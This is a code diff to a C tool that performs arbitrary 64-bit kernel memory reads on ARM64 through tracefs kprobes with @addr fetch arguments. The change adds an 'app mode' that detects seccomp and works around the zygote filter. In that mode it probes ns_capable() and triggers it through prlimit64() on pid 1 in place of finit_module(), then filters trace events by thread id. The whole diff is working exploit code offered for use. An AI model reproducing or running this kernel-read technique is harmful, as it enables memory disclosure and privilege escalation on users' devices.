@@ -14,6 +14,37 @@
 #define ARM64_SYS_FINIT    273L
 
 static char g_trace_root[160] = TRACE_DEFAULT_ROOT;
+static int g_kread_app_mode = -1;
+
+static int kread_probe_seccomp_mode(void)
+{
+    FILE *f = fopen("/proc/self/status", "r");
+    char line[256];
+    int mode = 0;
+
+    if (!f)
+        return 0;
+    while (fgets(line, sizeof(line), f)) {
+        if (!strncmp(line, "Seccomp:", 8)) {
+            mode = atoi(line + 8);
+            break;
+        }
+    }
+    fclose(f);
+    return mode != 0;
+}
+
+static int kread_app_mode_active(void)
+{
+    if (g_kread_app_mode < 0)
+        g_kread_app_mode = kread_probe_seccomp_mode();
+    return g_kread_app_mode;
+}
+
+static void kread_set_app_mode(int mode)
+{
+    g_kread_app_mode = mode;
+}
 
 static int tf_path(char *out, size_t cap, const char *rel)
 {
@@ -55,6 +86,12 @@ static int ensure_tracefs(void)
             sb_log("[*] tracefs root=%s\n", g_trace_root);
             return 0;
         }
+    }
+
+    if (kread_app_mode_active()) {
+        sb_log("VERIFY_FAIL tracefs unavailable in app mode; "
+               "seccomp blocks mount(2)\n");
+        return -1;
     }
 
     (void)mkdir("/sys/kernel/tracing", 0755);
@@ -177,12 +214,15 @@ static char *find_trace_line(char *text, const char *needle)
     return NULL;
 }
 
-/* Arbitrary 64-bit kernel reads via a `capable` kprobe with @addr fetch
- * args, triggered by finit_module(-1). */
+/* Arbitrary 64-bit kernel reads via a kprobe with @addr fetch args.
+ * Shell/root mode uses capable() + finit_module(-1).  An app process has
+ * a zygote seccomp filter that kills finit_module(2), so app mode uses
+ * ns_capable() + prlimit64() on a different-uid task instead. */
 static int kread_addrs(const uint64_t *addrs, int n, uint64_t *out)
 {
     static unsigned int seq;
-    char name[32], needle[40], spec[1024], path[256];
+    char name[32], needle[40], spec[1024], path[256], filt[64];
+    int app = kread_app_mode_active();
     int i, len, got = 0, attempt;
 
     if (n < 1 || n > 8)
@@ -190,7 +230,8 @@ static int kread_addrs(const uint64_t *addrs, int n, uint64_t *out)
     seq++;
     snprintf(name, sizeof(name), "rd%u", seq);
     snprintf(needle, sizeof(needle), "%s:", name);
-    len = snprintf(spec, sizeof(spec), "p:%s capable", name);
+    len = snprintf(spec, sizeof(spec), "p:%s %s", name,
+                   app ? "ns_capable" : "capable");
     for (i = 0; i < n; i++)
         len += snprintf(spec + len, sizeof(spec) - (size_t)len,
                         " w%d=@0x%llx", i,
@@ -202,6 +243,12 @@ static int kread_addrs(const uint64_t *addrs, int n, uint64_t *out)
         sb_log("[*] kread: probe write failed\n");
         return -1;
     }
+    if (app) {
+        snprintf(path, sizeof(path), "events/kprobes/%s/filter", name);
+        snprintf(filt, sizeof(filt), "common_pid == %ld\n",
+                 (long)syscall(__NR_gettid));
+        tf_write(path, filt);
+    }
     snprintf(path, sizeof(path), "events/kprobes/%s/enable", name);
     tf_write(path, "1\n");
     tf_trunc("trace");
@@ -209,7 +256,20 @@ static int kread_addrs(const uint64_t *addrs, int n, uint64_t *out)
     for (attempt = 0; attempt < 4 && !got; attempt++) {
         char *buf;
 
-        (void)syscall(ARM64_SYS_FINIT, -1L, "", 0L);
+        if (app) {
+            struct {
+                uint64_t cur;
+                uint64_t max;
+            } old_rlimit;
+
+            /* pid 1 has uid 0, so an app uid differs and prlimit64
+             * reaches ns_capable(CAP_SYS_RESOURCE).  The read result is
+             * harmless; we only need the kprobe to fire. */
+            (void)syscall(__NR_prlimit64, 1, 7 /* RLIMIT_NOFILE */,
+                          NULL, &old_rlimit);
+        } else {
+            (void)syscall(ARM64_SYS_FINIT, -1L, "", 0L);
+        }
         usleep(3000);
         tf_write("tracing_on", "0\n");
         buf = tf_read_all("trace", NULL);
